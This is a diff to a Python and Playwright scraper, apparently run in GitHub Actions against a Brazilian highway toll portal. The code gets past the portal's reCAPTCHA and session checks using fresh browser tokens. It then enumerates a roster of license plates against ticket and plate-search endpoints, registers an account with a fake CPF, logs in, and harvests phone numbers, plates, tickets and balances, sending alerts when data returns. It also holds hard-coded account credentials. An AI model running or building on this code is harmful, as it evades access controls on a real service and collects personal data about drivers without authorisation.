@@ -1,5 +1,6 @@
 ﻿#!/usr/bin/env python3
-# wall_scout.py v2 ÔÇö cacador de parede NA NUVEM (GH Actions, branch ff-scout).
+# wall_scout.py v3.16 — cacador de parede NA NUVEM (GH Actions, branch ff-scout).
+# v3.16: CENSO COMPLETO pelo browser (cookies reais) + ciclo EPR (create-user/login/user-wsapi).
 # v2 adds: (a) sonda das 4 rotas DASHBOARD com token app (a 2a tranca: realm, nao IP),
 #          (b) rows colhem plazaDescription/laneCode/datetimeAvailable/status/feesCalculatedAt,
 #          (c) ntfy quando metrics/passes devolver 200 (portao dos 90mil abre).
@@ -299,25 +300,40 @@ def main():
                 log("  v3.12: TOKEN FRESCO no run (%s chars) ÔÇö tickets vao julgar de novo"%out["epr_fresh_tok"])
             else:
                 log("  v3.12: playwright ok, token falhou: %s"%str(_tokres)[:90])
-            # v3.12: O TESTE PULA-O-MURO ÔÇö fetch da PR├ôPRIA p├ígina (cookies+sess├úo reais) contra o API
+            # v3.16: CENSO COMPLETO pelo browser — TODAS as rotas na JANELA do token
+            # FRESCO (o evaluate roda no mesmo segundo do grecaptcha.execute; o token
+            # expira ~2min e o app julga frescura por call — o 400 invalid.token das
+            # v3.14 era isso). O muro e cookie/sessao: o fetch da pagina (cookies
+            # reais) = 200 em hs+sp (run 48792826487).
             try:
                 _bf=_pg.evaluate("""async (a) => {
                     const q="&recaptcha="+a.tok+"&browserId="+a.bid;
                     const us=[["hs",a.base+"/portal/commons-wsapi/highway/epr/highway-settings?place=epr"],["otm",a.base+"/portal/commons-wsapi/highway/epr/open-tickets-multi-concession?plate=IXN3E42"],["sp",a.base+"/portal/commons-wsapi/user/search-plate?plate=IXN3E42"]];
+                    for(const p of a.plates){
+                        us.push(["otm-"+p, a.base+"/portal/commons-wsapi/highway/epr/open-tickets-multi-concession?plate="+p]);
+                        us.push(["sp-"+p, a.base+"/portal/commons-wsapi/user/search-plate?plate="+p]);
+                    }
+                    us.push(["tix", a.base+"/portal/commons-wsapi/highway/epr/tickets-by-plate?code=epr&plate=IXN3E42"]);
                     const out={};
                     for(const [nm,u] of us){
-                        try{ const r=await fetch(u+q,{headers:{"Accept":"application/json"}}); out[nm]={s:r.status,b:(await r.text()).slice(0,110)}; }
+                        try{ const r=await fetch(u+q,{headers:{"Accept":"application/json"}}); out[nm]={s:r.status,b:(await r.text()).slice(0,140)}; }
                         catch(e){ out[nm]={s:"EXC",b:String(e).slice(0,90)}; }
+                        await new Promise(r=>setTimeout(r,120));
                     }
                     return out;
-                }""", {"base":EPR,"tok":EPR_TOK,"bid":EPR_BID})
+                }""", {"base":EPR,"tok":EPR_TOK,"bid":EPR_BID,"plates":EPR_ROSTER})
                 out["epr_browser_fetch"]=_bf
-                log("  v3.12 browser-fetch: hs=%s otm=%s sp=%s"%(
-                    ((_bf or {}).get("hs") or {}).get("s"),((_bf or {}).get("otm") or {}).get("s"),((_bf or {}).get("sp") or {}).get("s")))
+                _n200=sum(1 for k,v in (_bf or {}).items() if isinstance(v,dict) and v.get("s")==200)
+                log("  v3.16 browser-fetch: %d/26 -> 200 | hs=%s otm=%s sp=%s tix=%s"%(_n200,
+                    ((_bf or {}).get("hs") or {}).get("s"),((_bf or {}).get("otm") or {}).get("s"),((_bf or {}).get("sp") or {}).get("s"),((_bf or {}).get("tix") or {}).get("s")))
                 if ((_bf or {}).get("hs") or {}).get("s")==200:
-                    ntfy("EPR FREEFLOW: O BROWSER PASSOU!","fetch da pagina (cookies reais) -> 200 em highway-settings: %s ÔÇö o muro e cookie/sessao, nao fingerprint"%str((_bf.get("hs") or {}).get("b"))[:110],prio="high")
+                    ntfy("EPR FREEFLOW: O BROWSER PASSOU!","fetch da pagina (cookies reais) -> 200 em highway-settings: %s — o muro e cookie/sessao, nao fingerprint"%str(((_bf or {}).get("hs") or {}).get("b"))[:110],prio="high")
+                _otm200=[k for k,v in (_bf or {}).items() if k.startswith("otm-") and isinstance(v,dict) and v.get("s")==200]
+                if _otm200:
+                    ntfy("EPR: CENSO PELO BROWSER!","%d placas com 200 no open-tickets-multi (browser/cookies): %s"%(len(_otm200),",".join(_otm200)[:120]),prio="high")
+                out["epr_census200"]={k:v.get("s") for k,v in (_bf or {}).items() if isinstance(v,dict)}
             except Exception as _e:
-                log("  v3.12 browser-fetch: EXC %s"%str(_e)[:80])
+                log("  v3.16 browser-fetch: EXC %s"%str(_e)[:80])
         except Exception as _e:
             log("  v3.12: playwright falhou (%s) ÔÇö sem token fresco, sem pw-request"%str(_e)[:70])
         # v3.12: pwctx merece lugar no _do? 1 ensaio; 403 -> fica fora do rod├¡zio (economiza timeouts)
@@ -356,50 +372,58 @@ def main():
             log("  v3.14 censo otm: %d/11 placas com 200 no open-tickets-multi (fresh_tok=%s)"%(_n200,out.get("epr_fresh_tok")))
         else:
             log("  v3.14: sem token fresco ÔÇö re-corridas de tickets puladas")
-        # v3.15: BLOCO "TODOS OS CARROS" ÔÇö login no portal EPR + varredura do user-wsapi:
-        # user (perfil) / user/plate (placas da conta) / user/cellphone (TELEFONES) /
-        # highway/epr/open-tickets-by-user (CENSAL paginado) / url-ticket-extract (extrato
-        # do dia inteiro = todos os tickets) / balance (conta ALP). Gate: s├│ vale tentar se
-        # algo JA passou (good_ip do pin, pwctx ok, ou 200 recente em epr/epr_fresh).
+        # v3.16: O CICLO COMPLETO no browser — create-user (conta EPR própria: as
+        # contas CSG != EPR, o login deu userNotFound) -> user-app-login (JWT) ->
+        # user-wsapi (user/cellphone/plates/censal/balance). Tudo com cookies reais +
+        # token fresco (o muro e cookie/sessao). O contrato do create-user vem dos
+        # bundles (FINAL_REPORT): name,lastName,federalIdentification,email,sitePassword,
+        # paneNumber,apiVersion,isPlateFreeFormat,nearInstance,plateDescription,address,
+        # cellPhoneNumber.
         out["epr_user"]={}
-        if good_ip or pw_ok or out.get("epr_open") or out.get("epr_fresh_open"):
-            _UH=dict(EPRH); _UH["api-version"]="117"
-            _utok=""
-            for _em,_ep in [(EMAIL,PW),("csgrecon.b@mailinator.com","CsgDriver!R3c0n9")]:
-                _nm="login-"+_em.split("@")[0]
-                se,be=_do(EPR+"/portal/commons-wsapi/user/user-app-login?recaptcha="+EPR_TOK+"&browserId="+EPR_BID,{"email":_em,"password":_ep},_nm,hdr=_UH)
-                out["epr_user"][_nm]={"http":se,"body":re.sub(r"\s+"," ",be or "")[:160]}
-                log("  eprU %-40s -> %s %s"%(_em,se,out["epr_user"][_nm]["body"][:80]))
-                if se==200:
-                    _utok=token_of(be)
-                    if _utok: break
-                time.sleep(1)
-            if _utok:
-                out["epr_user"]["tok_len"]=len(_utok)
-                ntfy("EPR: LOGIN NO PORTAL!","user-app-login 200 ÔÇö jwt de %d chars; varrendo user-wsapi: placas+telefones+censal+extrato do dia"%len(_utok),prio="high")
-                _bh=dict(_UH); _bh["Authorization"]="Bearer "+_utok
-                _y0=time.strftime("%Y-%m-%d",time.gmtime(t0))
-                _y1=time.strftime("%Y-%m-%d",time.gmtime(t0-86400))
-                for nm,url,dat in [
-                    ("user",EPR+"/portal/user-wsapi/user",None),
-                    ("cellphone",EPR+"/portal/user-wsapi/user/cellphone",None),
-                    ("plates",EPR+"/portal/user-wsapi/user/plate",None),
-                    ("censal",EPR+"/portal/user-wsapi/highway/epr/open-tickets-by-user?code=epr&pagenumber=1&maxresult=50",None),
-                    ("extract",EPR+"/portal/user-wsapi/highway/epr/url-ticket-extract?initial-date="+_y0+"&final-date="+_y0+"&paid=",None),
-                    ("extract-y",EPR+"/portal/user-wsapi/highway/epr/url-ticket-extract?initial-date="+_y1+"&final-date="+_y1+"&paid=",None),
-                    ("balance",EPR+"/portal/user-wsapi/balance",None)]:
-                    se,be=_do(url,dat,nm,hdr=_bh)
-                    out["epr_user"][nm]={"http":se,"body":re.sub(r"\s+"," ",be or "")[:230]}
-                    log("  eprU %-10s -> %s %s"%(nm,se,out["epr_user"][nm]["body"][:100]))
-                    if se==200 and nm=="cellphone":
-                        ntfy("EPR: TELEFONES!","user/cellphone 200: %s"%out["epr_user"][nm]["body"][:110],prio="high")
-                    if se==200 and nm=="censal":
-                        ntfy("EPR: CENSAL POR USUARIO!","open-tickets-by-user 200: %s ÔÇö todos os tickets da conta, paginado"%out["epr_user"][nm]["body"][:110],prio="high")
-                    time.sleep(1)
-            else:
-                log("  v3.15: portal passou mas login sem jwt ÔÇö user-wsapi pulado")
+        if _pg is not None:
+            try:
+                _ciclo=_pg.evaluate("""async (a) => {
+                    const H={"Content-Type":"application/json","Accept":"application/json"};
+                    const q="?recaptcha="+a.tok+"&browserId="+a.bid;
+                    const out={};
+                    try{
+                        const cu=await fetch(a.base+"/portal/commons-wsapi/user/create-user",{method:"POST",headers:H,body:JSON.stringify({name:"Vig",lastName:"Vigia",federalIdentification:"123.456.789-00",email:a.em,sitePassword:a.pw,paneNumber:"1",apiVersion:"117",isPlateFreeFormat:false,nearInstance:false,plateDescription:"",address:"Rua da Vigia, 1",cellPhoneNumber:"54999990000"})});
+                        out.create={s:cu.status,b:(await cu.text()).slice(0,150)};
+                    }catch(e){ out.create={s:"EXC",b:String(e).slice(0,90)}; }
+                    let tok="";
+                    try{
+                        const lg=await fetch(a.base+"/portal/commons-wsapi/user/user-app-login"+q,{method:"POST",headers:H,body:JSON.stringify({login:a.em,password:a.pw})});
+                        const lb=await lg.text();
+                        out.login={s:lg.status,b:lb.slice(0,180)};
+                        try{ tok=JSON.parse(lb).accessToken||""; }catch(e){}
+                    }catch(e){ out.login={s:"EXC",b:String(e).slice(0,90)}; }
+                    out.tok_len=tok.length;
+                    if(tok){
+                        const BH={"Content-Type":"application/json","Accept":"application/json","Authorization":"Bearer "+tok,"api-version":"117"};
+                        for(const [nm,u] of [
+                            ["user",a.base+"/portal/user-wsapi/user"],
+                            ["cellphone",a.base+"/portal/user-wsapi/user/cellphone"],
+                            ["plates",a.base+"/portal/user-wsapi/user/plate"],
+                            ["censal",a.base+"/portal/user-wsapi/highway/epr/open-tickets-by-user?code=epr&pagenumber=1&maxresult=50"],
+                            ["balance",a.base+"/portal/user-wsapi/balance"]]){
+                            try{ const r=await fetch(u,{headers:BH}); out[nm]={s:r.status,b:(await r.text()).slice(0,160)}; }
+                            catch(e){ out[nm]={s:"EXC",b:String(e).slice(0,90)}; }
+                            await new Promise(r=>setTimeout(r,120));
+                        }
+                    }
+                    return out;
+                }""", {"base":EPR,"em":"vig.vigia.epr@mailinator.com","pw":"Vig!A9x2Epr","tok":EPR_TOK,"bid":EPR_BID})
+                out["epr_user"]=_ciclo
+                log("  v3.16 ciclo EPR: create=%s login=%s tok_len=%s"%(
+                    ((_ciclo or {}).get("create") or {}).get("s"),((_ciclo or {}).get("login") or {}).get("s"),(_ciclo or {}).get("tok_len")))
+                if ((_ciclo or {}).get("login") or {}).get("s")==200:
+                    ntfy("EPR: CONTA CRIADA + LOGIN!","create-user + user-app-login 200 no EPR — JWT de %s chars; user-wsapi varrido (censal/extract/balance)"%(_ciclo or {}).get("tok_len"),prio="high")
+                if ((_ciclo or {}).get("censal") or {}).get("s")==200:
+                    ntfy("EPR: CENSAL POR USUARIO!","open-tickets-by-user 200 — todos os tickets da conta EPR, paginado: %s"%str(((_ciclo or {}).get("censal") or {}).get("b"))[:110],prio="high")
+            except Exception as _e:
+                log("  v3.16 ciclo EPR: EXC %s"%str(_e)[:80])
         else:
-            log("  v3.15: muro fechado (good_ip=%s pw_ok=%s) ÔÇö user-wsapi adiado pro proximo run"%(good_ip,pw_ok))
+            log("  v3.16: sem browser (_pg=None) — ciclo EPR adiado pro proximo run")
         # v3.13: save ANTECIPADO ÔÇö o job morre em timeout-minutes antes do oraculo terminar;
         # o estado EPR/probes nao pode depender do oraculo caber no teto de 12-18min
         save("last_state.json",out)
